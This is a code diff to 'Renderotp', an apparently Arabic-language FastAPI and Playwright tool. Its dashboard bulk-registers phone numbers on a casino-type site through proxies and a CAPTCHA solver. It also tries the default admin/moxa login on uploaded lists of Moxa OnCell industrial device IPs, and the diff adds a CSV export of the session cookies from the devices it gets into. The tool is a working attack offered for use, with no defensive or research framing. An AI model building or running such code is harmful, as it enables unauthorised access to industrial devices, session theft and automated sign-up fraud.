@@ -30,100 +30,262 @@ INDEX_HTML = """<!DOCTYPE html>
 <html dir="rtl" lang="ar">
 <head>
 <meta charset="utf-8">
-<title>Renderotp Panel</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Renderotp | لوحة التحكم</title>
+<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700&display=swap" rel="stylesheet">
 <style>
-  body{font-family:system-ui,sans-serif;background:#0f172a;color:#e2e8f0;padding:24px;max-width:1100px;margin:auto}
-  h1{color:#38bdf8}h2{color:#94a3b8;font-size:18px;margin-top:0}
-  .card{background:#1e293b;border-radius:12px;padding:20px;margin-bottom:20px}
-  .card-moxa{background:#1e293b;border:1px solid #8b5cf6;border-radius:12px;padding:20px;margin-bottom:20px}
-  label{display:block;margin-top:12px;color:#94a3b8;font-size:14px}
-  input,button{width:100%;padding:10px;border-radius:8px;border:none;font-size:14px;box-sizing:border-box}
-  input{background:#0f172a;color:#e2e8f0;margin-top:4px;border:1px solid #334155}
-  button{background:#38bdf8;color:#0f172a;font-weight:bold;cursor:pointer;margin-top:16px}
-  button:hover{background:#0ea5e9}button:disabled{background:#475569;cursor:not-allowed}
-  .btn-moxa{background:#8b5cf6;color:white}.btn-moxa:hover{background:#7c3aed}
-  .row{display:flex;gap:12px}.row>div{flex:1}
-  .status{padding:12px;background:#0f172a;border-radius:8px;margin-top:12px;font-family:monospace;font-size:13px}
-  table{width:100%;border-collapse:collapse;margin-top:12px;font-size:12px}
-  th,td{padding:6px;border-bottom:1px solid #334155;text-align:right;vertical-align:top}
-  th{color:#38bdf8}
-  .ok{color:#22c55e}.fail{color:#ef4444}.pend{color:#eab308}
-  .progress{height:8px;background:#0f172a;border-radius:4px;overflow:hidden;margin-top:8px}
-  .progress-bar{height:100%;background:#38bdf8;transition:width .3s}
-  a{color:#38bdf8}
+  :root {
+    --bg: #0b0f19;
+    --card-bg: rgba(17, 24, 39, 0.7);
+    --border: rgba(255, 255, 255, 0.08);
+    --text: #f3f4f6;
+    --text-muted: #9ca3af;
+    --accent-blue: #0ea5e9;
+    --accent-purple: #8b5cf6;
+    --accent-green: #10b981;
+    --danger: #ef4444;
+  }
+  * { box-sizing: border-box; }
+  body {
+    font-family: 'Cairo', sans-serif;
+    background-color: var(--bg);
+    background-image: 
+      radial-gradient(circle at 15% 50%, rgba(14, 165, 233, 0.08), transparent 25%),
+      radial-gradient(circle at 85% 30%, rgba(139, 92, 246, 0.08), transparent 25%);
+    color: var(--text);
+    margin: 0; padding: 20px;
+    display: flex; justify-content: center;
+    min-height: 100vh;
+  }
+  .container { width: 100%; max-width: 1000px; }
+  
+  /* Header */
+  .header {
+    text-align: center; margin-bottom: 30px;
+    animation: fadeIn 0.5s ease;
+  }
+  .header h1 {
+    font-size: 28px; margin: 0;
+    background: linear-gradient(to right, var(--accent-blue), var(--accent-purple));
+    -webkit-background-clip: text; -webkit-text-fill-color: transparent;
+  }
+  .header p { color: var(--text-muted); font-size: 14px; margin-top: 5px; }
+
+  /* Tabs */
+  .tabs {
+    display: flex; gap: 10px; margin-bottom: 20px;
+    overflow-x: auto; padding-bottom: 5px;
+  }
+  .tab-btn {
+    background: var(--card-bg);
+    border: 1px solid var(--border);
+    color: var(--text-muted);
+    padding: 12px 24px;
+    border-radius: 12px;
+    cursor: pointer;
+    font-family: inherit;
+    font-weight: 600;
+    font-size: 15px;
+    transition: all 0.3s ease;
+    white-space: nowrap;
+    flex: 1;
+  }
+  .tab-btn:hover { background: rgba(255,255,255,0.05); color: var(--text); }
+  .tab-btn.active {
+    background: rgba(14, 165, 233, 0.15);
+    border-color: var(--accent-blue);
+    color: var(--accent-blue);
+    box-shadow: 0 0 15px rgba(14, 165, 233, 0.2);
+  }
+  .tab-btn.moxa.active {
+    background: rgba(139, 92, 246, 0.15);
+    border-color: var(--accent-purple);
+    color: var(--accent-purple);
+    box-shadow: 0 0 15px rgba(139, 92, 246, 0.2);
+  }
+
+  /* Cards */
+  .card {
+    background: var(--card-bg);
+    backdrop-filter: blur(12px);
+    -webkit-backdrop-filter: blur(12px);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 24px;
+    margin-bottom: 20px;
+    box-shadow: 0 8px 32px rgba(0,0,0,0.3);
+    display: none;
+    animation: slideUp 0.4s ease;
+  }
+  .card.active { display: block; }
+
+  h2 { font-size: 18px; margin-top: 0; margin-bottom: 20px; color: var(--text); display: flex; align-items: center; gap: 8px; }
+
+  /* Forms */
+  label { display: block; margin-bottom: 8px; color: var(--text-muted); font-size: 13px; font-weight: 600; }
+  input, button { font-family: inherit; }
+  input[type="text"], input[type="number"], input[type="password"], input[type="file"] {
+    width: 100%; padding: 12px; margin-bottom: 16px;
+    background: rgba(0,0,0,0.3); border: 1px solid var(--border);
+    border-radius: 10px; color: var(--text); font-size: 14px;
+    transition: border-color 0.3s ease;
+  }
+  input:focus { outline: none; border-color: var(--accent-blue); }
+  
+  .grid-3 { display: grid; grid-template-columns: repeat(auto-fit, minmax(150px, 1fr)); gap: 15px; }
+  .grid-2 { display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 15px; }
+
+  /* Buttons */
+  .btn {
+    width: 100%; padding: 14px; border: none; border-radius: 10px;
+    font-weight: 700; font-size: 16px; cursor: pointer;
+    transition: transform 0.2s ease, box-shadow 0.2s ease;
+    display: flex; justify-content: center; align-items: center; gap: 8px;
+  }
+  .btn:active { transform: scale(0.98); }
+  .btn:disabled { opacity: 0.6; cursor: not-allowed; transform: none; }
+  .btn-blue { background: linear-gradient(135deg, #0ea5e9, #2563eb); color: white; }
+  .btn-blue:hover { box-shadow: 0 0 20px rgba(14, 165, 233, 0.4); }
+  .btn-purple { background: linear-gradient(135deg, #8b5cf6, #6d28d9); color: white; }
+  .btn-purple:hover { box-shadow: 0 0 20px rgba(139, 92, 246, 0.4); }
+  .btn-green { background: linear-gradient(135deg, #10b981, #059669); color: white; }
+  .btn-green:hover { box-shadow: 0 0 20px rgba(16, 185, 129, 0.4); }
+
+  /* Status & Tables */
+  .status-box {
+    padding: 15px; background: rgba(0,0,0,0.4); border-radius: 10px;
+    margin-top: 15px; font-size: 14px; display: none;
+    border-right: 4px solid var(--accent-blue);
+  }
+  .progress-wrap { height: 6px; background: rgba(255,255,255,0.1); border-radius: 3px; margin: 15px 0; overflow: hidden; }
+  .progress-bar { height: 100%; width: 0%; background: var(--accent-blue); transition: width 0.3s ease; }
+  .progress-bar.purple { background: var(--accent-purple); }
+
+  .table-container { max-height: 400px; overflow-y: auto; margin-top: 15px; border-radius: 10px; border: 1px solid var(--border); }
+  table { width: 100%; border-collapse: collapse; text-align: right; font-size: 13px; }
+  th { background: rgba(0,0,0,0.4); padding: 12px; color: var(--text-muted); position: sticky; top: 0; }
+  td { padding: 12px; border-bottom: 1px solid var(--border); }
+  tr:last-child td { border-bottom: none; }
+  
+  .badge { padding: 4px 10px; border-radius: 20px; font-size: 11px; font-weight: 700; }
+  .badge-success { background: rgba(16, 185, 129, 0.2); color: #34d399; }
+  .badge-fail { background: rgba(239, 68, 68, 0.2); color: #f87171; }
+  .badge-pending { background: rgba(245, 158, 11, 0.2); color: #fbbf24; }
+
+  .download-link {
+    display: none; margin-top: 15px; text-align: center;
+    text-decoration: none; color: white; padding: 10px;
+    background: rgba(16, 185, 129, 0.2); border: 1px solid var(--accent-green);
+    border-radius: 8px; font-size: 14px; font-weight: 600; transition: all 0.3s;
+  }
+  .download-link:hover { background: rgba(16, 185, 129, 0.3); }
+
+  @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+  @keyframes slideUp { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
 </style>
 </head>
 <body>
-  <h1>🎯 Renderotp — لوحة التحكم</h1>
-
-  <!-- قسم تسجيل المواقع -->
-  <div class="card">
-    <h2>⚙️ تسجيل المواقع (Playwright)</h2>
-    <form id="form">
-      <label>ملف الأرقام (txt):</label>
-      <input type="file" id="phones_file" accept=".txt" required>
-      <div class="row">
-        <div><label>مقدمة الدولة:</label><input type="text" id="country_code" value="+970" required></div>
-        <div><label>عدد الدورات:</label><input type="number" id="cycles" value="1" min="1" required></div>
-        <div><label>فاصل (ث):</label><input type="number" id="delay" value="5" min="1" required></div>
-      </div>
-      <label>رابط الموقع (BASE_URL):</label>
-      <input type="text" id="base_url" placeholder="https://real-site.com" required>
-      <label>البروكسي (اختياري):</label>
-      <input type="text" id="proxy_url" placeholder="http://user:pass@ip:port">
-      <button type="submit" id="startBtn">🚀 بدء التسجيل</button>
-    </form>
-    <div class="status" id="status" style="display:none"></div>
-    <div id="resultsContainer" style="display:none">
-      <div class="progress"><div class="progress-bar" id="progressBar" style="width:0%"></div></div>
-      <p id="progressText"></p>
-      <table id="resultsTable">
-        <thead><tr><th>#</th><th>رقم</th><th>حالة</th><th>سبب</th></tr></thead>
-        <tbody></tbody>
-      </table>
+  <div class="container">
+    <div class="header">
+      <h1>⚡ Renderotp Dashboard</h1>
+      <p>منصة الأتمتة والتحكم المتقدمة</p>
     </div>
-  </div>
 
-  <!-- قسم Moxa OnCell -->
-  <div class="card-moxa">
-    <h2>🔐 تسجيل Moxa OnCell (Playwright)</h2>
-    <form id="moxaForm">
-      <label>ملف الأهداف (IP:port أو IP فقط - سطر لكل هدف):</label>
-      <input type="file" id="moxa_file" accept=".txt" required>
-      <div class="row">
-        <div><label>اسم المستخدم:</label><input type="text" id="moxa_user" value="admin" required></div>
-        <div><label>كلمة المرور:</label><input type="password" id="moxa_pass" value="moxa" required></div>
-      </div>
-      <button type="submit" id="moxaBtn" class="btn-moxa">🔓 بدء الدخول</button>
-    </form>
-    <div class="status" id="moxaStatus" style="display:none"></div>
-    <div id="moxaResultsContainer" style="display:none">
-      <div class="progress"><div class="progress-bar" id="moxaProgressBar" style="width:0%;background:#8b5cf6"></div></div>
-      <p id="moxaProgressText"></p>
-      <table id="moxaResultsTable">
-        <thead><tr><th>#</th><th>الهدف</th><th>حالة</th><th>ملاحظة</th></tr></thead>
-        <tbody></tbody>
-      </table>
+    <!-- Tabs Navigation -->
+    <div class="tabs">
+      <button class="tab-btn active" onclick="switchTab('tab-casino', this)">🎰 تسجيل المواقع</button>
+      <button class="tab-btn moxa" onclick="switchTab('tab-moxa', this)">🔐 أجهزة Moxa</button>
+      <button class="tab-btn" onclick="switchTab('tab-inspector', this)">🕵️ المفتش</button>
     </div>
-  </div>
 
-  <!-- قسم الفحص -->
-  <div class="card">
-    <h2>🕵️ مفتش الصفحات</h2>
-    <form action="/inspect" method="get" target="_blank">
-      <label>رابط الفحص:</label>
-      <input type="text" name="url" placeholder="example.com">
-      <label>بروكسي (اختياري):</label>
-      <input type="text" name="proxy" placeholder="http://user:pass@ip:port">
-      <button type="submit">🔍 فحص</button>
-    </form>
+    <!-- ================= TAB: CASINO ================= -->
+    <div id="tab-casino" class="card active">
+      <h2>⚙️ إعدادات التسجيل</h2>
+      <form id="form">
+        <label>ملف الأرقام (txt):</label>
+        <input type="file" id="phones_file" accept=".txt" required>
+        
+        <div class="grid-3">
+          <div><label>مقدمة الدولة:</label><input type="text" id="country_code" value="+970" required></div>
+          <div><label>عدد الدورات:</label><input type="number" id="cycles" value="1" min="1" required></div>
+          <div><label>فاصل (ثانية):</label><input type="number" id="delay" value="5" min="1" required></div>
+        </div>
+        
+        <label>رابط الموقع (BASE_URL):</label>
+        <input type="text" id="base_url" placeholder="https://real-site.com" required>
+        
+        <label>البروكسي (اختياري):</label>
+        <input type="text" id="proxy_url" placeholder="http://user:pass@ip:port">
+        
+        <button type="submit" id="startBtn" class="btn btn-blue">🚀 بدء التسجيل</button>
+      </form>
+      
+      <div class="status-box" id="status"></div>
+      <div id="resultsContainer" style="display:none">
+        <div class="progress-wrap"><div class="progress-bar" id="progressBar"></div></div>
+        <p id="progressText" style="font-size:13px; color:var(--text-muted)"></p>
+        <div class="table-container">
+          <table id="resultsTable">
+            <thead><tr><th>#</th><th>الرقم</th><th>الحالة</th><th>السبب</th></tr></thead>
+            <tbody></tbody>
+          </table>
+        </div>
+      </div>
+    </div>
+
+    <!-- ================= TAB: MOXA ================= -->
+    <div id="tab-moxa" class="card">
+      <h2>🔐 تسجيل أجهزة Moxa OnCell</h2>
+      <form id="moxaForm">
+        <label>ملف الأهداف (IP أو IP:Port):</label>
+        <input type="file" id="moxa_file" accept=".txt" required>
+        
+        <div class="grid-2">
+          <div><label>اسم المستخدم:</label><input type="text" id="moxa_user" value="admin" required></div>
+          <div><label>كلمة المرور:</label><input type="password" id="moxa_pass" value="moxa" required></div>
+        </div>
+        
+        <button type="submit" id="moxaBtn" class="btn btn-purple">🔓 بدء الدخول الآلي</button>
+      </form>
+      
+      <div class="status-box" id="moxaStatus"></div>
+      <div id="moxaResultsContainer" style="display:none">
+        <div class="progress-wrap"><div class="progress-bar purple" id="moxaProgressBar"></div></div>
+        <p id="moxaProgressText" style="font-size:13px; color:var(--text-muted)"></p>
+        <a id="moxaDownloadLink" class="download-link" href="#">📥 تحميل النتائج الناجحة (CSV)</a>
+        <div class="table-container">
+          <table id="moxaResultsTable">
+            <thead><tr><th>#</th><th>الهدف</th><th>الحالة</th><th>الملاحظة</th></tr></thead>
+            <tbody></tbody>
+          </table>
+        </div>
+      </div>
+    </div>
+
+    <!-- ================= TAB: INSPECTOR ================= -->
+    <div id="tab-inspector" class="card">
+      <h2>🕵️ مفتش الصفحات</h2>
+      <form action="/inspect" method="get" target="_blank">
+        <label>رابط الفحص:</label>
+        <input type="text" name="url" placeholder="example.com" required>
+        <label>بروكسي (اختياري):</label>
+        <input type="text" name="proxy" placeholder="http://user:pass@ip:port">
+        <button type="submit" class="btn btn-green">🔍 فحص الصفحة</button>
+      </form>
+    </div>
+
   </div>
 
 <script>
-// --- منطق التسجيل (Playwright) ---
-const form=document.getElementById('form');
-const statusEl=document.getElementById('status');
-const resultsContainer=document.getElementById('resultsContainer');
+function switchTab(tabId, btn) {
+  document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+  document.querySelectorAll('.card').forEach(c => c.classList.remove('active'));
+  btn.classList.add('active');
+  document.getElementById(tabId).classList.add('active');
+}
+
+// --- Casino Logic ---
+const form=document.getElementById('form'), statusEl=document.getElementById('status'), resultsContainer=document.getElementById('resultsContainer');
 let currentJob=null, pollTimer=null;
 
 form.addEventListener('submit',async e=>{
@@ -138,37 +300,31 @@ form.addEventListener('submit',async e=>{
   fd.append('base_url',document.getElementById('base_url').value);
   fd.append('proxy_url',document.getElementById('proxy_url').value);
   try{
-    const r=await fetch('/start',{method:'POST',body:fd});
-    const data=await r.json();
+    const r=await fetch('/start',{method:'POST',body:fd}); const data=await r.json();
     if(!r.ok) throw new Error(data.detail||'خطأ');
-    currentJob=data.job_id;
-    statusEl.textContent=`✅ بدأت العملية (${data.total} محاولة)`;
-    resultsContainer.style.display='block';
-    startPolling();
+    currentJob=data.job_id; statusEl.textContent=`✅ بدأت العملية (${data.total} محاولة)`;
+    resultsContainer.style.display='block'; startPolling();
   }catch(err){statusEl.textContent='❌ '+err.message;btn.disabled=false;}
 });
 function startPolling(){if(pollTimer)clearInterval(pollTimer);pollTimer=setInterval(fetchStatus,2000);}
 async function fetchStatus(){
   if(!currentJob)return;
   try{
-    const r=await fetch('/status/'+currentJob);
-    const data=await r.json();
+    const r=await fetch('/status/'+currentJob); const data=await r.json();
     const pct=data.total?Math.round(data.done/data.total*100):0;
     document.getElementById('progressBar').style.width=pct+'%';
     document.getElementById('progressText').textContent=`${data.done} / ${data.total} (${pct}%) — ${data.status}`;
     const tb=document.querySelector('#resultsTable tbody');tb.innerHTML='';
     data.results.slice().reverse().forEach((r,i)=>{
-      const cls=r.status==='otp_pending'?'pend':r.status==='success'?'ok':'fail';
-      tb.innerHTML+=`<tr><td>${data.results.length-i}</td><td>${r.phone}</td><td class="${cls}">${r.status}</td><td>${r.reason||''}</td></tr>`;
+      let badge = r.status==='otp_pending'?'<span class="badge badge-pending">OTP</span>':r.status==='success'?'<span class="badge badge-success">نجح</span>':'<span class="badge badge-fail">فشل</span>';
+      tb.innerHTML+=`<tr><td>${data.results.length-i}</td><td dir="ltr">${r.phone}</td><td>${badge}</td><td>${r.reason||''}</td></tr>`;
     });
     if(['completed','error','stopped'].includes(data.status)){clearInterval(pollTimer);document.getElementById('startBtn').disabled=false;}
   }catch(e){console.error(e);}
 }
 
-// --- منطق Moxa ---
-const moxaForm=document.getElementById('moxaForm');
-const moxaStatus=document.getElementById('moxaStatus');
-const moxaResultsContainer=document.getElementById('moxaResultsContainer');
+// --- Moxa Logic ---
+const moxaForm=document.getElementById('moxaForm'), moxaStatus=document.getElementById('moxaStatus'), moxaResultsContainer=document.getElementById('moxaResultsContainer');
 let currentMoxaJob=null, moxaPollTimer=null;
 
 moxaForm.addEventListener('submit',async e=>{
@@ -180,31 +336,31 @@ moxaForm.addEventListener('submit',async e=>{
   fd.append('user',document.getElementById('moxa_user').value);
   fd.append('password',document.getElementById('moxa_pass').value);
   try{
-    const r=await fetch('/start-moxa',{method:'POST',body:fd});
-    const data=await r.json();
+    const r=await fetch('/start-moxa',{method:'POST',body:fd}); const data=await r.json();
     if(!r.ok) throw new Error(data.detail||'خطأ');
-    currentMoxaJob=data.job_id;
-    moxaStatus.textContent=`✅ بدأ الفحص (${data.total} هدف)`;
-    moxaResultsContainer.style.display='block';
-    startMoxaPolling();
+    currentMoxaJob=data.job_id; moxaStatus.textContent=`✅ بدأ الفحص (${data.total} هدف)`;
+    moxaResultsContainer.style.display='block'; startMoxaPolling();
   }catch(err){moxaStatus.textContent='❌ '+err.message;btn.disabled=false;}
 });
-
 function startMoxaPolling(){if(moxaPollTimer)clearInterval(moxaPollTimer);moxaPollTimer=setInterval(fetchMoxaStatus,2000);}
-
 async function fetchMoxaStatus(){
   if(!currentMoxaJob)return;
   try{
-    const r=await fetch('/status-moxa/'+currentMoxaJob);
-    const data=await r.json();
+    const r=await fetch('/status-moxa/'+currentMoxaJob); const data=await r.json();
     const pct=data.total?Math.round(data.done/data.total*100):0;
     document.getElementById('moxaProgressBar').style.width=pct+'%';
     document.getElementById('moxaProgressText').textContent=`${data.done} / ${data.total} (${pct}%) — ${data.status}`;
     const tb=document.querySelector('#moxaResultsTable tbody');tb.innerHTML='';
+    let successCount = 0;
     data.results.slice().reverse().forEach((res,i)=>{
-      const cls=res.status==='success'?'ok':'fail';
-      tb.innerHTML+=`<tr><td>${data.results.length-i}</td><td dir="ltr" style="text-align:left">${res.target}</td><td class="${cls}">${res.status}</td><td dir="ltr" style="text-align:left;font-size:10px">${res.reason||''}</td></tr>`;
+      if(res.status==='success') successCount++;
+      let badge = res.status==='success'?'<span class="badge badge-success">نجح</span>':'<span class="badge badge-fail">فشل</span>';
+      tb.innerHTML+=`<tr><td>${data.results.length-i}</td><td dir="ltr" style="text-align:left">${res.target}</td><td>${badge}</td><td dir="ltr" style="text-align:left;font-size:11px">${res.reason||''}</td></tr>`;
     });
+    if(successCount > 0){
+      const dl = document.getElementById('moxaDownloadLink');
+      dl.style.display='block'; dl.href='/download-moxa/'+currentMoxaJob;
+    }
     if(['completed','error','stopped'].includes(data.status)){clearInterval(moxaPollTimer);document.getElementById('moxaBtn').disabled=false;}
   }catch(e){console.error(e);}
 }
@@ -219,23 +375,43 @@ async def index(): return INDEX_HTML
 @app.get("/health")
 async def health(): return {"status": "ok", "has_api_key": bool(TWOCAPTCHA_API_KEY)}
 
+# ================= DOWNLOAD MOXA SUCCESS =================
+@app.get("/download-moxa/{job_id}")
+async def download_moxa(job_id: str):
+    job = MOXA_JOBS.get(job_id)
+    if not job: raise HTTPException(404, "job not found")
+    
+    buf = io.StringIO()
+    w = csv.writer(buf)
+    # الأعمدة: الهدف، الحالة، الكوكيز
+    w.writerow(["Target", "Status", "Cookies"])
+    
+    count = 0
+    for r in job["results"]:
+        if r.get("status") == "success":
+            w.writerow([r.get("target", ""), r.get("status", ""), r.get("cookies", "")])
+            count += 1
+            
+    if count == 0:
+        raise HTTPException(400, "لا توجد نتائج ناجحة للتحميل")
+        
+    buf.seek(0)
+    return StreamingResponse(
+        iter([buf.getvalue()]),
+        media_type="text/csv",
+        headers={"Content-Disposition": f'attachment; filename="moxa_success_{job_id}.csv"'},
+    )
+
 # ================= ROUTES MOXA =================
 @app.post("/start-moxa")
-async def start_moxa(
-    file: UploadFile = File(...),
-    user: str = Form(...),
-    password: str = Form(...)
-):
+async def start_moxa(file: UploadFile = File(...), user: str = Form(...), password: str = Form(...)):
     raw = await file.read()
     text = raw.decode("utf-8", errors="ignore")
     targets = [ln.strip() for ln in text.splitlines() if ln.strip() and not ln.startswith("#")]
-    
     if not targets: raise HTTPException(400, "الملف فارغ")
 
     job_id = str(uuid.uuid4())[:8]
-    MOXA_JOBS[job_id] = {
-        "status": "running", "total": len(targets), "done": 0, "results": []
-    }
+    MOXA_JOBS[job_id] = {"status": "running", "total": len(targets), "done": 0, "results": []}
     asyncio.create_task(run_moxa_job(job_id, targets, user, password))
     return {"job_id": job_id, "total": len(targets)}
 
@@ -252,49 +428,34 @@ async def run_moxa_job(job_id, targets, user, password):
         job["done"] += 1
     job["status"] = "completed"
 
-# ================= MOXA LOGIC (Async Playwright) =================
 async def moxa_login_async(target_str, user, pw, timeout=15000):
     res = {"target": target_str, "status": "failed", "reason": ""}
-    
-    # تحليل الهدف لدعم IP:port و http/https
     scheme = "http"
     host = target_str
     if target_str.startswith("https://"):
-        scheme = "https"
-        host = target_str.replace("https://", "").split("/")[0]
+        scheme = "https"; host = target_str.replace("https://", "").split("/")[0]
     elif target_str.startswith("http://"):
         host = target_str.replace("http://", "").split("/")[0]
-        
     base = f"{scheme}://{host}"
 
     try:
         async with async_playwright() as p:
-            browser = await p.chromium.launch(
-                headless=True,
-                args=["--no-sandbox", "--disable-dev-shm-usage"]
-            )
+            browser = await p.chromium.launch(headless=True, args=["--no-sandbox", "--disable-dev-shm-usage"])
             ctx = await browser.new_context(ignore_https_errors=True)
             page = await ctx.new_page()
             
-            # 1. فتح صفحة تسجيل الدخول
             await page.goto(f"{base}/Login.asp", wait_until="networkidle", timeout=timeout)
-            
-            # 2. إدخال البيانات والضغط
             await page.fill('input[name="Username"]', user)
             await page.fill('input[name="Password"]', pw)
             await page.click('input[name="Submit"]')
             await page.wait_for_load_state("networkidle", timeout=timeout)
             
-            # 3. التحقق من النجاح
             await page.goto(f"{base}/home.asp", wait_until="networkidle", timeout=timeout)
             content = await page.content()
             
-            ok = "toplogo" in content and "InputPassword" not in content
-            
-            if ok:
+            if "toplogo" in content and "InputPassword" not in content:
                 res["status"] = "success"
                 res["reason"] = "Login Successful"
-                # حفظ الكوكيز
                 cookies = await ctx.cookies()
                 res["cookies"] = json.dumps(cookies)
             else:
@@ -303,24 +464,21 @@ async def moxa_login_async(target_str, user, pw, timeout=15000):
             await browser.close()
     except Exception as e:
         res["reason"] = str(e)[:100]
-        
     return res
 
-# ================= ROUTES PLAYWRIGHT (Existing) =================
+# ================= ROUTES CASINO =================
 def _parse_proxy(proxy_str):
     if not proxy_str: return None
     p = urlparse(proxy_str)
     server = f"{p.scheme}://{p.hostname}:{p.port}" if p.port else f"{p.scheme}://{p.hostname}"
     d = {"server": server}
-    if p.username and p.password:
-        d["username"], d["password"] = p.username, p.password
+    if p.username and p.password: d["username"], d["password"] = p.username, p.password
     return d
 
 @app.get("/inspect", response_class=HTMLResponse)
 async def inspect(url: str = "", proxy: str = ""):
     url = url.strip()
-    if not url.startswith(("http://", "https://")):
-        url = "https://" + url if not url.startswith("//") else "https:" + url
+    if not url.startswith(("http://", "https://")): url = "https://" + url if not url.startswith("//") else "https:" + url
     
     async with async_playwright() as p:
         launch_args = {"headless": True, "args": ["--disable-blink-features=AutomationControlled", "--no-sandbox", "--disable-dev-shm-usage", "--disable-gpu"]}
@@ -341,11 +499,9 @@ async def inspect(url: str = "", proxy: str = ""):
             }""")
             shot = await page.screenshot()
             info["screenshot_b64"] = base64.b64encode(shot).decode()
-            
             rows = "".join(f"<tr><td>{i+1}</td><td>{f['tag']}</td><td>{f['type']}</td><td>{f['name']}</td><td>{f['id']}</td><td>{f['placeholder']}</td><td>{f['text']}</td><td>{f['aria']}</td></tr>" for i, f in enumerate(info["inputs"]))
-            return f"""<!DOCTYPE html><html dir="rtl"><head><meta charset="utf-8"><title>Inspect</title><style>body{{font-family:system-ui;background:#0f172a;color:#e2e8f0;padding:24px;max-width:1100px;margin:auto}}h1,h2{{color:#38bdf8}}table{{width:100%;border-collapse:collapse;font-size:12px;margin:12px 0}}th,td{{padding:6px;border-bottom:1px solid #334155;text-align:right}}th{{color:#38bdf8}}code{{background:#1e293b;padding:2px 6px;border-radius:4px}}</style></head><body><h1>🕵️ نتيجة الفحص</h1><p><b>URL:</b> <code>{info['url']}</code></p><p><b>Title:</b> <code>{info['title']}</code></p><img src="data:image/png;base64,{info['screenshot_b64']}" style="max-width:100%;border-radius:8px"><h2>🔍 الحقول والأزرار ({len(info['inputs'])})</h2><table><thead><tr><th>#</th><th>tag</th><th>type</th><th>name</th><th>id</th><th>placeholder</th><th>text</th><th>aria</th></tr></thead><tbody>{rows}</tbody></table><p><a href="/">← رجوع</a></p></body></html>"""
-        finally:
-            await browser.close()
+            return f"""<!DOCTYPE html><html dir="rtl"><head><meta charset="utf-8"><title>Inspect</title><style>body{{font-family:system-ui;background:#0f172a;color:#e2e8f0;padding:24px;max-width:1100px;margin:auto}}h1,h2{{color:#38bdf8}}table{{width:100%;border-collapse:collapse;font-size:12px;margin:12px 0}}th,td{{padding:6px;border-bottom:1px solid #334155;text-align:right}}th{{color:#38bdf8}}code{{background:#1e293b;padding:2px 6px;border-radius:4px}}</style></head><body><h1>🕵️ نتيجة الفحص</h1><p><b>URL:</b> <code>{info['url']}</code></p><p><b>Title:</b> <code>{info['title']}</code></p><img src="data:image/png;base64,{info['screenshot_b64']}" style="max-width:100%;border-radius:8px"><h2>🔍 الحقول والأزرار ({len(info['inputs'])})</h2><table><thead><tr><th>#</th><th>tag</th><th>type</th><th>name</th><th>id</th><th>placeholder</th><th>text</th><th>aria</th></tr></thead><tbody>{rows}</tbody></table><p><a href="/">← رجوع للوحة</a></p></body></html>"""
+        finally: await browser.close()
 
 @app.post("/start")
 async def start(file: UploadFile = File(...), country_code: str = Form(...), cycles: int = Form(...), delay: int = Form(...), base_url: str = Form(...), proxy_url: str = Form(None)):
@@ -394,7 +550,6 @@ async def run_one(browser, solver, phone, country_code, reg_url, cycle, job_id):
         await page.goto(reg_url, wait_until="domcontentloaded", timeout=45000)
         await page.wait_for_timeout(2500)
         
-        # محاولة بسيطة للإدخال
         for sel in ['input[type="tel"]', 'input[name*="phone" i]']:
             el = await page.query_selector(sel)
             if el: await el.fill(f"{country_code}{phone}"); break
